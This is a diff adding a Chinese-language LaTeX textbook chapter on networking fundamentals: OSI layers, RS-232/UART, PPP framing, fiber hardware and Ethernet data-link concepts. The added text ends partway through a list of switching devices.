@@ -1,0 +1,4366 @@
+\adminchapter{
+  莊周遊乎雕陵之野，睹一異鵲，自南方來者，翼廣七尺，目大運寸，感周之顙，而
+  集於栗林。
+}{images/bird.pdf}
+\chapter{網路管理}
+網路要溝通，兩邊傳輸要有管理，例如什麼時候開始，什麼時候結束，要用電話講話，
+還是要用喊的，還是要靠旗子，講的是中文，日文還是英文，講到一半斷掉了，怎麼
+辦。要不要算錢，一分鐘多少錢，所有聽到的名詞都是不同管理辦法而已，甲方跟乙
+方講好的辦法稱為 protocol。
+\\\\
+ISO 7 layers 是學網路一定會的基本管理分類學，甲方乙方內的分層，從總經理到
+小職員，總經理才會跟對方總經理談，對談的窗口為 interface。
+\begin{itemize}
+\item physical 實體層，layer 1，例如網路線多粗，接腳有幾根，電壓訊號幾伏
+  特等等規定， 在很多產品中為 phy 的應用產品。
+\item data link ，layer 2， 兩個相同地位實體端點傳輸的管理方法，例如火車
+  運輸，台北到萬華站，但這只有火車能到的點而已，不同方法就是不同 data link
+  ，業界中講的 LAN (local area network) 通常就是 含 layer 2 以下，常見的有
+  ethernet , atm, frame relay, token ring ...。Layer 2 的地址就只有車站與
+  車站間，機場與機場間的識別方法地址。
+\item network ，layer 3，跨越多個 data link 實體點從出發點到目的地的定位
+  方法，從台北家到美國旅館， 從走路，公眾運輸，飛機等等是需要不同實體點運
+  輸方式才會到真正目的地。internet 中就是 IP 的 header 定義，IP 的地址是
+  從頭到尾經過很多 layer 2 的地址。
+\item transport， network 層傳輸時的管理方法，例如誤點了怎麼辦等等。internet
+  中就是 TCP/UDP 定義。
+\item session， 使用者進入到離開網路傳輸的管理，例如當打電話從台北到美國
+  時，整段時間與傳輸使用的設備資源頻寬的確保與管理規格，Quality of Service
+  (QoS)。
+\item presentation， 不同內容呈現方式，例如不同語言的交換，轉換像 unicode 的
+  標準，壓縮解壓縮，傳輸內容加密解密標準。internet 中例如 TLS 定義。
+\item application， 一般應用程式的管理，像 http 網頁傳輸，檔案傳輸等等。
+\end{itemize}
+或者說任何有 header 結構需要解讀傳來傳去的都算是有 protocol ，因此所有東
+西都是 protocol，連 filesystem 前面的 meta data 都算是一種 protocol。
+所有傳輸就是一層一層不斷的封裝(encapsulation)，傳遞，拆解(fragmentation)，
+解讀產生的結果， 簡單 protocol 可以單靠電路負責，但通常都是複雜 protocol，
+也因此這些工作都是靠軟體 driver 完成的。
+\\\\
+我們聽到的晶片, controller ，說穿了就是不同 protocol 的硬體解讀者，不管是
+memory controller, interrupt controller, ethernet controller, IDE/SATA/SCSI
+controller, PCI bus controller, Xmodem/Ymodem/Zmodem ... 都只是某種 protocol
+標準的解讀晶片。
+\\\\
+而 protocol 中，最常見的大分類就是
+\begin{itemize}
+\item 控制(也叫命令)，傳輸開始，結束，重傳，等待等等控制命令。
+\item 資料(資料內容)，真正傳輸內容資料。
+\item 狀態(傳輸步驟)，目前傳輸完成，正確，錯誤等不同狀態指示。
+\end{itemize}
+所有的規定都其實只是傳輸規格的一部分而已，而有的規定像 ethernet ，fiber
+channel 可能跨了好幾層，或者其實在 data link 層，內部廠家又有分層
+規格讓晶片實做更好分工，有些小廠家專做某一小分層的晶片做得好就很有名。
+有些以前大 mainframe, mini computer 的規格因為 pc 的風潮而倒在沙灘上的
+規格太多了， 過去常見 pc 跟 driver 底層有關的傳輸 protocol
+\\\\
+cpu 指令集
+\begin{itemize}
+\item x86 PC 電腦的工業標準。
+\item powerpc, mips, 古老想跟 x86 競爭的 RISC CPU 標準。
+\item arm, 吃掉目前大部分 embedded 系統。
+\item risc-v, 新一代 opensource 沒有版權費的定義。
+\end{itemize}
+主機板內的bus傳輸
+\begin{itemize}
+\item pcie 目前統一天下的 internal bus，重點是 serial 傳輸。
+\item pci 改進 isa 老舊無法自動溝通傳輸參數的缺點，還是 parallel 傳輸。
+\item isa/spi 古老 PC 的 bus 標準，現在都掛在 PCI 後。
+\item i2c 傳統 server 內週邊的慢速 serial bus，現在多掛在 PCI 後。
+\end{itemize}
+主機板外
+\begin{itemize}
+\item usb 目前統一天下的外部連接設備 protocol，過去鍵盤，印表機，滑鼠
+  ，掃描器等設備都是很多種傳輸 protocol的。
+\item serial rs232 最基本仍在大型機器管理的外部 layer 1。
+\item pc 鍵盤 是的，pc 鍵盤也是傳輸 protocol，跟 ps/2 鍵盤，usb 鍵盤
+  傳輸 protocol 都不一樣。
+\item parallel IBM 定義出本來用在印表機上的外部界面。
+\end{itemize}
+網路
+\begin{itemize}
+\item uart 搭配 rs232 的 data link protocol。
+\item tcp/ip 目前世界網路的 protocol。
+\item ethernet 區域網路霸主，但現在連廣域網路，光纖網路也走 ethernet 了。
+  不僅吃掉 LAN, WAN 連 SAN 最後都吃掉的網路王者。
+\item atm 古老被認為很棒的網路 protocol，曾用在電話網路 SS7 swicth 等地方，
+  不知道現在是否還活著。
+\end{itemize}
+儲存
+\begin{itemize}
+\item ide/ata 古老 PC 的硬碟傳輸 protocol。
+\item scsi 比 ata 強大的傳輸 protocol。
+\item sata/sas 使用 ata 與 scsi 命令的 serial 界面硬碟訊號。
+\item nvme 新傳輸 protocol 來處理高速的新 flash 晶片。
+\item fiber channel 高級的網路儲存設備 layer 2 protocol，但太貴，敵不過
+  ethernet 的低價與接受度，跟 atm 一樣整盤輸輸去。
+\item data ethernet/iscsi 吃掉 fiber channel 的罪魁禍首。
+\end{itemize}
+network topology 是更大 deployment 佈署網路的結構關係圖，這通常是指
+layer 2 data link 的關係圖，不要以為這只有在實際網路，連主機板內都有網路拓樸。
+\begin{itemize}
+\item star 現在都用這種 star 的方式，這種需要有個實際中心交換機器，
+  甚至連主機板內的傳輸 PCIe 都改用這種 star 的拓樸。
+\item bus 不需要交換機器。
+\item ring 管理上通常機器要傳輸時，需要先拿到一個 token 才能傳輸。
+\end{itemize}
+\begin{center}
+\includegraphics[width=0.7\textwidth]{images/network-topology.png}
+\end{center}
+整個世界網路 traffic 從家裡到世界大概是這樣的
+\begin{small}
+\begin{verbatim}
+computer -> switch -> 家裡router -> 光纖或電話線或同軸電纜 ->
+機房router -> switch -> router -> 海底電纜 ->
+遠方機方 router -> switch -> router -> 光纖或電話線或同軸電纜 ->
+機房 router -> switch -> server
+\end{verbatim}
+\end{small}
+不同 protocol， 不同傳輸界面例如電話線，有線電視同軸電纜，海底電纜等 interface
+接頭會不同，機器上會有兩種以上不同接頭 interface， 機器裡面會有轉換不同
+protocol，不管是 layer 1 的電氣特性， layer 2 的錯誤處理等等問題，反正又是轉
+換轉換再轉換，那為什麼有這麼多種轉換，因為傳輸速度，距離，應用不同，就如同，
+從走路，轉換車子，轉換飛機，輪船一樣，港口，車站，機場都有兩種以上交通工具到達
+點， 是轉換 interface，如同 switch, router 一樣。
+\\\\
+如果用電話線，家裡要買這種 router/modem
+\begin{center}
+\includegraphics[height=0.2\textheight]{images/dsl-modem.png}
+\end{center}
+如果用有線電視的話，家裡要買這種 router/modem
+\begin{center}
+\includegraphics[height=0.2\textheight]{images/cable-modem.png}
+\end{center}
+Cisco 機房中心的 router ，可以看出他有同軸電纜，雙絞線，光纖等接頭。
+\begin{center}
+\includegraphics[width=0.7\textwidth]{images/cisco-router.png}
+\end{center}
+各種不同硬體接頭
+\begin{itemize}
+  \item 光纖接頭，layer 2 走 ethernet, atm ... 等可以用。裡面也是很多種
+    ，目前區域網路用比較大宗是 LC 接頭， ethernet 現在高速也可以走光纖。
+  \item 同軸電纜，ethernet 用來走 ethernet, cable modem 走電視訊號，古早
+    ethernet 的 topology 如果是 bus 型的，就用同軸電纜。
+  \item RJ45 接頭， 這是目前用最多的 star topology ethernet 接線，
+    規格接線顏色有兩種 T568A T568B，傳輸有 Tx (送) Rx (收)，所以傳輸線兩端以
+    前是要 cross over 對絞的，12 對到 36, 45 對到 78，不過這在 100M ethernet
+    以上好的晶片公司都有 auto MDI-X 就比較隨便了。
+    \begin{center}
+      \includegraphics[width=0.7\textwidth]{images/rj45-cable.png}
+    \end{center}
+  \item 電信接頭 \href{https://en.wikipedia.org/wiki/Registered_jack#RJ11}
+  {RJ11} 電話線，上面走各種 xDSL protocol。
+\end{itemize}
+光纖通訊聽起來很酷， 目前家裡面如果直接拉光纖線，相關的設備有
+\begin{itemize}
+  \item AON active optical network, 這是 ISP router，會把光訊號 route 到終
+    端使用者。
+  \item PON passive optical network, 這是 ISP 把光訊號分開的裝置，
+    1-> 2, 4, 8, … 32 , 分開後光源強度也會減弱。
+  \item GPON gigabit PON, ATM 封裝 packet, 可包含 voice, 有線電視 cable，
+    ethernet 訊號，或 FTTH 訊號。
+  \item EPON ethernet PON，改用 ethernet 訊號封裝。
+  \item GEPON gigabit EPON, 用在 gigabit optical ethernet。
+\end{itemize}
+一般公司家裡內的光纖網路 GEPON or EPON 是 IEEE standard ，其他是 telecom
+protocol，同樣是 ethernet 封裝，EPON PON 的訊號光源是不一樣的。
+\begin{itemize}
+  \item OLT Optical line terminal, 在 ISP 那邊使用把傳統電子訊號, voice, 
+    有線電視 cable，ethernet 等等合成 (aggregation) 轉為光
+  \item ONT optical network terminal, 從 GPON 裡面擷取出想要的訊號並轉為電子
+    訊號， ONT 出來的 ethernet 訊號已經是 electrical ethernet 訊號了。
+  \item ONU optical network unit, ONU 也是轉換光源到電子訊號機子，不過比較
+    是單純轉換成不同類比像電話，電視，data ethernet，沒有明確接終端 port。
+\end{itemize}
+家裡會用，會買的應該是 ONT + router，只不過台灣現在好像都是中華電信提供，沒有
+自己買的，自己買的要小心是 GPON/PON ONT 還是 EPON/GEPON ONT，對外有 WAN ONT
+的接 GPON， 接進來後硬體雖直上網卡或高級 switch 上也能有光纖 LAN ethernet，但
+那個 GPON SFP 模組裡面 GPON protocol 有 authentication 的，一般 ISP 給的 ONT
+裡面有 firmware 才會連上，不然就要了解 firmware 怎麼連上 ISP 的，才能用 Linux
+工具做 authentication。
+\\\\
+一般光源有
+\begin{itemize}
+\item multimode 能多種光源的混和合成光傳輸，距離較短。
+  distance,
+\item single mode 僅能單一光源的傳輸，但距離可以拉好幾公里長。
+\end{itemize}
+phy 包含了
+\href{https://en.wikipedia.org/wiki/Small_Form-factor_Pluggable}
+{Small Form-factor Pluggable (SFP) transciver}
+與
+\href{https://en.wikipedia.org/wiki/Optical_fiber_connector}
+{線 connector 接頭}， 種類繁多，但最常用的 SFP 如下
+\begin{itemize}
+\item SFP (100M 1G), SFP+ (10G) SFP28 25 100G
+\item QSFP (4G) , QSFP+ (40G) QSFP28
+\end{itemize}
+在 10G ethernet 中
+\begin{itemize}
+\item 10Gbase T rj45 雙絞線使用。
+\item 10Gbase SR, LR local LAN 使用標準。
+\item 10Gbase SW, LW WAN ethernet 與 SONET/SDH 設備轉接，為了匹配 SONET,SDH
+  訊號跟速率跟 10GBase SR,LR不一樣
+\end{itemize}
+在 1G local ethernet 中
+\begin{itemize}
+\item 1000base T rj45 雙絞線使用。
+\item 1000base SX LAN 非常多使用，multimode 的光訊號，不同波長都能處理。
+\item 1000base LX 長距離的 single mode 雷射，能到 10 公里。
+\item 1000base LH 不是 ieee 的標準，通常是vendor 提供的特別 sfp, 能夠到
+  70公里遠。
+\end{itemize}
+線材粗細雷射波長 transceiver 接頭等參數， 不同的 combination 造成不同的 802.x
+規格與 10xxx Base XX，例如 LR 用 1310nm 波長光源，能傳 10 公里。
+\\\\
+光纖線 connector 種類也繁多，但最多使用的是 LC 接頭，SC 接頭
+\begin{itemize}
+\item LC connector 由於 ethernet 是雙向通訊，所以要兩根線的 LC 接頭，這是
+  常在公司家裡 ethernet switch 用的。
+\item SC connector UPC APC (8 degree angle)，多用在遠距離機房。
+\end{itemize}
+家裡若買了 10G 網路卡 + 10G switch 的，多半就是搭配 SFP+, SR/LR, LC 接線頭。
+\\\\
+packet 只要進到電信公司，一樣有 IP 接住，一樣走 switch，只是 backbone switch
+是更強大更多接頭的機器， 然後再根據目的地位址又傳到另一端接頭，如果是到國外的
+IP，就最後出去
+\href{https://en.wikipedia.org/wiki/List_of_international_submarine_communications_cables}
+{國際間海底電纜}，到達遠方後一樣不同 interface 接頭，拆解，switching，根據
+IP route 到不同地方再接出去。
+\\\\
+現今世界網路都是 Internet 的軟體世界，Internet 的管理一樣有很多看不見的黑手，
+除了底層電子電路規格的 IEEE, 各種 protocol 提出者 IETF 到商業公司都在後面。
+為了確保 packet 的傳輸路徑 (routing) 快速有效，有以下定義
+\\\\
+autonomous system (AS) 是一個大型網路或操縱一個大網路的管理群組統稱，例如
+Internet Service Provider (ISP) 提供網路服務，像 IP 地址都是一種網路資源，
+每一個 AS 都有註冊一個獨一無二的 Autonomous System Number (ASN 號碼)，能夠
+讓 router 交換 動態 routing 資訊確保有效率的 routing，各國電信公司，各國政府
+大企業，ISP 都是，例如 Google 的 ASN 號碼是 AS15169。有以下特點
+\begin{itemize}
+\item Single Administrative Entity\\
+  使用單一 routing 管理規範，所有 router 在 AS 內的必須遵守同一種規則來
+  轉傳資料。
+\item Unique ASN\\
+  由 Internet Assigned Numbers Authority (IANA) 指定的全球獨一無二 ASN。
+\item Internet Backbone\\
+  所有的 AS 形成 Internet 基本骨幹網路確保資料到達最後目的地。
+\item Routing Protocol (BGP)\\
+  AS 們彼此使用 Border Gateway Protocol (BGP) 來交換動態 routing 資訊。
+\end{itemize}
+telecom network 與 datacom network 之爭在於
+傳統的電信電話也是有網路的，只不過使用的 protocol 不是現在一般 internet 熟悉
+的 ethernet, TCP/IP，SS7 與 ATM 網路是電信網路常用的 protocol，電話由來已久，
+所以很多機器也用很久了，電話號碼就是一種類似 IP 定址的方式，還有發電信簡訊的
+SMS (Short Message Service)等等，由於當初 internet 的應用太有趣了，telecom
+的世界慢慢被侵蝕。
+\\\\
+真正的實體傳輸媒體， 其實所有遠距離傳輸電子訊號都不是正方波型訊號，當我們
+講訊號訊號時，這詞很模糊， 電子傳送訊號與內容解讀是兩件不同的事，所謂 digital
+signal 是 010101... 這樣的波形，傳送的自然是 digital data 010111...，但連續波
+形的 analog signal 也能傳送 digital data/content，digital data 講的是內容解讀
+呈現的資料，只要是傳送內容是 010101010...這種的都是 digital data。
+
+\section{RS-232/UART}
+RS-232 是使用很廣，簡單，古老的 layer 1 傳輸 protocol，他有定義
+\begin{itemize}
+  \item 電氣特性，這例如 1 是 -15V \~{} -3V，0 是 3V \~{} 15V  (logic level)，
+    最快一秒傳多少 (baud rate)， 最大吃幾安培電流， 訊號時間延遲等等
+  \item 線材接腳定義。有 9 pin，25 pin 接腳等等，每根接腳在傳輸中什麼意義，包
+    含 Tx，Rx，接地，速度控制怎麼告訴對方等等。
+\end{itemize}
+
+RS-232 的電子訊號波形
+
+\begin{figure}[H]
+  \center
+  \includegraphics[width=0.5\linewidth]{images/rs-232.png}
+  \caption{RS-232 傳遞 K 字元電子訊號波形}
+\end{figure}
+
+所以他是 digital signal 與 digital data 傳輸，這是 K 這個字，是 01001011 ，最
+左邊是 UART start bit，所以是 high，所以接下來 LSB 是 11010010，由於 RS-232
+1 是負的 low，0 是正的 high，所以是 low low high low high high low high。
+\\\\
+遠距離的 serial line 必須接上 modem，把數位訊號變成類比訊號，藉由以前的電話線
+遠距傳輸，到對方的 modem 再轉回來。 IBM 給了連結 DTE 與 DCE 的技術名詞，DTE
+(data terminal equipment) 就是電腦， DCE(data circuit terminating equipment)
+就是 modem。這是因為傳遠方時， 需要考量訊號衰減，雜訊干擾等因素，
+要克服這些困難，需要所謂載波，必須先將簡單的 010101.... 轉換調變，
+再用能收送傳統類比電路的設備收送，須先 modulized，與反解 de-modulized，所以叫
+modem，所以以前撥接是 rs-232 從電腦出去，接一台 modem，再接電話線出去。
+\\\\
+其中最重要對軟體來說就是 flow control 流速控制的選項，因為其實他只有 Tx, Rx
+兩根線傳 1 bit 1 bit 的資料，所以最簡單不需要標準的 9 pin, 25 pin ，可以只用
+3 根線， 5 根線就可以連，如果是 9 pin, 25 pin 雖然有 pin 腳，但晶片沒有處理
+這些 pin 腳訊號也沒用，兩根線用來處理流量控制
+
+\begin{itemize}
+  \item RTS 表示 ready to send，DTE 要求 DCE 送訊號。
+  \item CTS 表示 clear to send，DCE 準備接收訊號。
+\end{itemize}
+
+所以常在 VT100/RS-232 terminal 選項上看到這些選擇，如果是電腦虛擬 terminal，像
+xterm，就不需要，如果是 /dev/ttyS 有晶片有 9pin 的，就可能可以用，有的 embedded
+system 上也可以，但有的連線是很簡單的 4 條線，這種也沒有 RTS/CTS flow control
+，通常 terminal 軟體有所謂 Xon/Xoff\ref{sec:soft-flow-ctrl} 的 flow control
+可以設定。
+\\\\
+RS-232 只有定義 logic level， 並沒有定義什麼資料時候開始，什麼時候結束，
+RS-232 所定義的 DTR, DSR, RTS, CTS 這些都是電子訊號 signal，不是有意義的
+byte data， 也沒有定義像 USB 上面可接多個設備的識別方法 (enumeration, id,
+1號設備，2號設備 ...)， 所以 RS-232 嚴格說並不是 bus， 進電腦，還有跟遠方通訊
+的 layer 2 都須其他的 layer 2 protocol 幫忙。
+
+  \subsection{UART}
+  進電腦的 protocol 是 UART (universal asynchronous receiver-transmitter)
+  ，所以常聽到的傳統 PC 8650/16550 晶片其實是 RS-232/UART 晶片，會幫忙處理
+  UART protocol，他定義 byte 什麼是開始，byte 什麼是結束，也有 fifo buffer
+  把 serial 1bit1bit 轉成電腦內 parallel 1 byte 1byte，通常有 16 \~{} 128
+  bytes 的 fifo 記憶體可以等待收與送，所以也有定義軟體的 flow control
+  Xon/Xoff，在 data bits 前放 0x11 尾巴放 0x13 等於 RTS/CTS。
+  \\\\
+  組成為
+  \begin{itemize}
+    \item idle 1 bit。
+    \item start 1 bit。
+    \item data 這可以有 5 \~{} 9 bits 的選擇。
+    \item parity 這可有可無，有的話，有保障，但速度就變慢了。
+    \item stop 這可以有 1 bit 或 2 bits。
+  \end{itemize}
+  如圖
+  \begin{figure}[H]
+    \center
+    \includegraphics[width=0.5\linewidth]{images/uart.png}
+    \caption{UART start-stop 8N1 定義}
+  \end{figure}
+  通常用 8N1 表示 data bit 是 8 bits，沒有 parity 然後用 1 bit stop。
+
+  \subsection{PPP}
+  PPP (point-to-point) 屬於 data link layer，layer 2，網路拓樸是點對點的
+  protocol 用在兩邊專線上，家裡到電信公司機房也是專線 ，所以家裡到機房用 ppp，
+  古早用 DSL 撥接也用 PPP。
+  \\\\
+  傳統上走 rs-232 撥接的點對點，但由於家裡進來網路， 電腦都在 ethernet 裡面，
+  所以連某 ethernet 裡面的點對點要用 PPPoE。
+  \\\\
+  PPP 有 3 個主要 protocol 成員組成，其中的好處也在裡面。
+  \begin{itemize}
+    \item 封裝 header (encapsulation)，接在從上層切割下來的 data 前面的 header
+      ，靠類似 HDLC 的 data frame， 來跟 RS232 或者其他 layer 1 電信線路溝通。
+      HDLC 是古早用來連接電信線路與電腦網路的 protocol，PPP 只是拿他的設計，變
+      化某些定義
+
+      \begin{table}[H]
+        \center
+        \begin{tabular}{*{7}{|l}|}
+        \hline
+        flag & address & control & protocol & information & padding & FCS\\
+        \hline
+          1 & 1 & 1 & 1 or 2 or 3 & 變化長度 & 變化長度 & 2 or 4\\
+        \hline
+        \end{tabular}
+        \caption{PPP encapsulation frame}\label{tab:ppp-frame}
+      \end{table}
+      其中
+      \begin{itemize}
+        \item flag 0x7E 表示 frame 開始與結束。
+        \item address 0xFF 表示 broadcast。
+        \item control 0x03 表示 unnumbered data。
+        \item protocol 是 payload 是什麼 type，LCP 是 0xC021，直接 IP 就是
+          0x0021，NCP 裡面 0x80xx 例如 0x8021 表示後續的 information 是用 NCP
+          裡面的 IPCP (IP control protocol)，0x8029 是蘋果 apple talk，0x803F
+          用來得到 Windows NetBIOS 位址，0x8057 是得到 IPv6。
+        \item information 就是 data payload，從 0 到最大長度，內定是 1500，
+          裡面藏著的就是 LCP 或者 IPCP 的 packet。
+        \item padding 就是不滿最大長度的補足，可有可無。
+        \item FCS 就一般 CRC32 checksum 錯誤檢查值。
+      \end{itemize}
+      當資料從 UART/RS-232 接腳出來，要轉成 PPP 跟遠方連線要先封裝 header。
+    \item 一個 \href{https://en.wikipedia.org/wiki/Link_Control_Protocol}
+      {LCP (link control protocol)} 負責真正 layer 2 的連線建立，測試，
+      功能選擇，這裡面有遠端 login 的 authentication 用 PAP, 
+      CHAP\ref{sec:chap-pap} 或 EAP，由於 PAP 是沒有加密的明碼， 且會把
+      password 經由網路傳給 server，就不要使用 PAP 比較好。
+      \\\\
+      LCP 還有 loop detection 會偵測到兩點有沒有形成一個 loop 永遠玩不完，還有
+      資料要不要壓縮等功能選項，這些選項會在 LCP 的 packet 中裡面設定。
+    \item 一個 NCP (network control protocol) 各種不同 control protocol 負責
+      跟上面 layer 3 network address 溝通選擇的參數，使用
+      \href{https://en.wikipedia.org/wiki/Internet_Protocol_Control_Protocol}
+      {IPCP} 得到 IP， 使用 IPXCP 得到 Novell IPX，使用 NBFCP 得到 Windows
+      NetBIOS frame 位址等等。
+  \end{itemize}
+  使用這些溝通會有 PPP 的幾個 phase
+  \begin{itemize}
+    \item link dead，當 link 失敗，例如掛斷電話。
+    \item link establishment phase，layer 2 開始 LCP 部份。
+    \item authentication phase 進入 LCP 密碼 login 檢查。
+    \item network layer protocol phase 成功後用 NCP 裡面的不同 layer 3 建立。
+    \item link termination phase 密碼 login 失敗。
+  \end{itemize}
+  PPP 軟體要能處理這些 header 裡面定義選項，通常會先送 LCP authentication 的
+  PPP frame，處理完密碼 login，後續用 NCP 裡面的 IPCP 或其他 control protocol
+  建立 layer 3 的連線。
+
+\section{Ethernet}
+ethernet 是 datacom 最流行的通訊 protocol 標準， 涵蓋 layer 1 與 layer 2 的
+規格， IEEE 的 \href{https://en.wikipedia.org/wiki/IEEE_802}{802} 標準家族是
+有關 LAN 的 protocol 家族，目前比較跟日常使用有關的
+\begin{itemize}
+\item \href{https://en.wikipedia.org/wiki/IEEE_802.3}{802.3} ethernet
+  相關 protocol。
+  \begin{itemize}
+    \item 802.3ac 802.1q VLAN 的相關規定
+    \item 802.3ad 802.1ax ethernet Link Aggregation LACP network bonding,
+      nic teaming。
+    \item 802.3af Power over Ethernet (PoE) (15.4w)
+    \item 802.3at Power over Ethernet 2 (PoE+) (30w)
+    \item 802.3bt Power over Ethernet 2 (PoE++) (90w)
+  \end{itemize}
+\item 802.1d bridge 基本的 bridging, spanning tree
+\item 802.1q virutal LAN , 含有 VLAN 的管理型 bridging
+\item 802.1ab LLDP layer 2 的網路設備 discover protocol
+\item 802.1x Port Based Network Access Control, 需要認證才發 IP 的管理。
+\item 802.1ax Link Aggregation LACP network bonding, nic teaming，用來把
+  多個 physical port 連結成一個大的虛假傳輸 port 做法。
+\item 802.11 wireless LAN
+\end{itemize}
+802.1 是後來 802.3 的後繼標準，更大的抽象範圍，不只特別 ethernet 的，不過
+現在世界基本上被 ethernet 給佔領了，ethernet 的成功也是歸功於便宜，簡單，
+美國公司先做出來，不要版權，跟 PC 一樣，台灣公司跟著越做越便宜越好，就主宰
+市場了。
+
+\subsection{ethernet 電子訊號}
+10M ethernet 長這樣，所以他是遠距 analog singal 傳 digital data，100M, gigabit
+ethernet 又長不一樣，其他不同 protocol 的也不一樣
+\begin{figure}[H]
+\begin{center}
+  \includegraphics[width=0.7\textwidth]{images/eth-machester.png}
+  \caption{10M Ethernet electrical signal}\label{fig:eth-machester}
+\end{center}
+\end{figure}
+phy 層電路包含了電氣特性，要多少伏特，要怎樣 encode，encode 不是光上層
+protocol header 有，在電子訊號中也有，10M ethernet 訊號用所謂
+\href{https://en.wikipedia.org/wiki/Manchester_code}
+{manchester encode}，後來100M 改用
+\href{https://en.wikipedia.org/wiki/4B5B}
+{4B/5B encode}，這些電子特性， encode，使用傳輸介質設計，都是為了兩邊
+clock 的 校準方便，傳輸速度距離，電磁輻射干擾等等問題。
+\\\\
+phy 層上接 data link 的 mac 層，外面需要 transceiver 接到 interface，如果是
+10BaseTx 的 transceiver，那就是 RJ45 接 10M 的雙絞線，如果是光纖，那就是之前
+說的 SFP 這些 interface。
+\begin{figure}[H]
+\begin{center}
+  \includegraphics[height=0.2\textheight]{images/eth-phy.png}
+  \caption{Ethernet phy Layer}\label{fig:ethernet-phy}
+\end{center}
+\end{figure}
+
+\subsection{ethernet data link}
+ethernet packet frame 長這樣， 7 bytes 的 preamble, 1 byte 的 SFD
+(start frame delimiter) 
+\begin{figure}[H]
+\begin{center}
+  \center
+  \includegraphics[width=0.7\textwidth]{images/ethernet-frame.png}
+  \caption{Ethernet Frame}\label{fig:ethernet-frame}
+\end{center}
+\end{figure}
+裡面分
+\begin{itemize}
+  \item mac (medium access control) 層，負責例如實體位址格式，確認 layer
+    2 的 protocol frame 什麼開始與結束，checksum 等功能。
+  \item mii (media independent interface) 層，是 mac 與 phy 連結的標準化
+    interface，負責不同 mac 與不同硬體轉換層，例如 mac 可能是 ethernet II，
+    VLAN 的 frame， phy 可能是光纖，雙絞線，他們間的傳輸界面是標準化的，這
+    標準包含了 mii 晶片的 register 定義，所以 firmware 都照標準寫，可以用不
+    同公司的 phy, mac，這後來也延伸很多例如在 giga, 為 GMII。
+\end{itemize}
+ethernet 對於交通的管控方法，主要是 ethernet 晶片要有能力做到的
+\begin{itemize}
+  \item CSMA/CD (Carrier-sense multiple access with collision detection)\\
+    Carrier-Sense 是說每個網路晶片會發出一個電子脈衝波 carrier，
+    晶片根據收
+    到網路上的 carrier 來決定什麼時候傳送 packet。
+    multiple access 是說 ethernet 內多個節點(電腦)都能發出傳送訊號，
+    collision detect 是說當在傳送時間內有另一節點也發送訊號，則發生
+    collision， collision 發生時，必須停止傳送，並對網路發出 jam (壅塞) 電子
+    訊號，等待一個由演算法產生的隨機(random)時間再傳送。這種只能等待一方傳送
+    或接收的方法稱為 half duplex，能同時收送的為 full duplex (全雙工)。
+    CSMA/CD 在現代 full duplex 高速網路中已經沒有用了。
+  \item MAC address\\
+    有 6 bytes，在 collision domain 內是唯一識別 ID， 前三碼是
+    \href{https://standards-oui.ieee.org/oui/oui.txt}{OUI}， 這是要跟 IEEE
+    註冊的， Organizationally unique identifier，可以知道是哪家公司的網卡
+    晶片。
+  \item \href{https://en.wikipedia.org/wiki/EtherType}{EtherType}\\
+    是用來表示上層 protocol 是什麼讓後續軟體知道怎麼處理 Payload 的 ID，
+    例如 IPV4 是0x0800，ARP 是0x0806，蘋果的 AppleTalk 是 0x809B。
+  \item nway, autonegotiation, auto mdi-x\\
+    傳輸需要兩邊有很多參數必須相同，速度，能接收大小，錯誤處理等等，隨著
+    越來越複雜，晶片必須有 autonego 機制，nway 原本是國家半導體公司的方法，
+    在100M Base T 的時候，ieee 根據 nway 定義了 autonego 的 protocol，要建立
+    link 前先要決定速度 speed 與雙工模式 (full duplex)。
+    \\\\
+    在10base T 雙絞線傳輸時，會有送方 (Tx) 收方 (Rx)，所以晶片裡面要有 pin
+    腳 MDI 與 MDI-X 定義， 12 是 Tx 還是 Rx 要先決定，所以如果線兩端晶片
+    (網卡對hub) 都是 MDI 則 12 是 Tx 端，要連到 36 Rx 端，線是兩端需為 12
+    -> 36, 45 -> 78， 如果晶片一端是在 MDI，一端在 MDI-X，則線兩端不須對絞
+    12->12, 34->34, 56->56, 78->78， 這在施工時有時會有錯誤造成困擾，因此有
+    auto mdi-x (medium-dependent interface cross)，這做法 10base T 的晶片會在
+    Tx 一直送 linking pulse，所以只要在 Rx 沒有發現回應， 就會隨機時間的
+    flip (跳換 Tx, Rx)，直到發現 link 起來了。
+    \\\\
+    default 網卡一連上，會先自動用 10base T 訊號，最後用 autonego protocol
+    ，就知道雙方相連的參數。 不過對絞 mdi，mdi-x 這件事在 gigabit 以上就不
+    需要了，因為傳送時 8 pin 同時可以都是 Tx 也是 Rx ，已經沒有區別，還有
+    autonego 也在 gigabit 以上是必須晶片必備的功能。
+  \item mtu and jumbo frame\\
+    mtu (maximum transmission unit) 指的是 pdu (protocol data unit) 長度，
+    也就是光後面 data 部份的大小，pdu 大小是跟 CSMA/CD 的 carrier sense 有
+    關，是有計算過的，mtu 由 frame 上看是 1500 bytes， 但後來 Cisco
+    機器中有能處理 9000(9180) 的晶片稱為 jumbo frame，本來跟 IEEE 提案是
+    EtherType 為 0x8870 用來表示長度，但這不是上層軟體需要的必須資訊，一直沒
+    有通過，這不是標準也必須兩邊的晶片都有能力處理，要設定不然會出現錯誤。
+  \item broadcast\\
+    當 destination 位址是 ff:ff:ff:ff:ff:ff 時，為 broadcast 網址，所有晶片
+    都會收進來處理，即使 bridge 上的 port 也會收送出去，multicast 在 IEEE
+    定義是 01:80:C2:00:00:00 到 01:80:C2:FF:FF:FF 有細微的分類定義 。
+    broadcast 在應用上在於 protocol 很多初始的詢問，需要廣播讓所有機器都
+    能接到並回應。
+  \item promisuous mode\\
+    正常網路晶片是比對 destination MAC address 不是自己時，就不理他，當晶片
+    在這個 mode 下時，所有的 packet 還是會收進來，並且會 interrupt CPU
+    往 OS 回報。
+\end{itemize}
+針對上面的 ethernet 管制方法與 topology，而有基本機器做為 star 的交換中心
+\begin{itemize}
+  \item repeater - hub\\
+    只是單純的重新放大電子訊號，不要讓訊號隨距離衰減，多 port 串在一起的
+    multiport repeater 叫 hub，由於電子訊號會失真，所以距離與 hub 數量是
+    有限制的，能堆疊 (stackable) 的數量也是有限制的。 這只在早年使用，隨
+    著晶片設計越來越成熟， 現在已經沒在用這種 half duplex 機器。 由於後來
+    full duplext switch 的盛行， IEEE 802.3 在 2011 年已經把 repeater 規
+    格失效不再用了。
+    \\\\
+    collision domain 表示在這 domain 內的機器，有可能發生 collision 導致
+    重傳，如果一群機器發生 collision 太多，則應該要切割成不同 collision
+    domain 避免網路擁擠，hub, repeater 並無法切開 collision，所有用 hub
+    連結機器都會 collision。
+  \item bridge - bridge\\
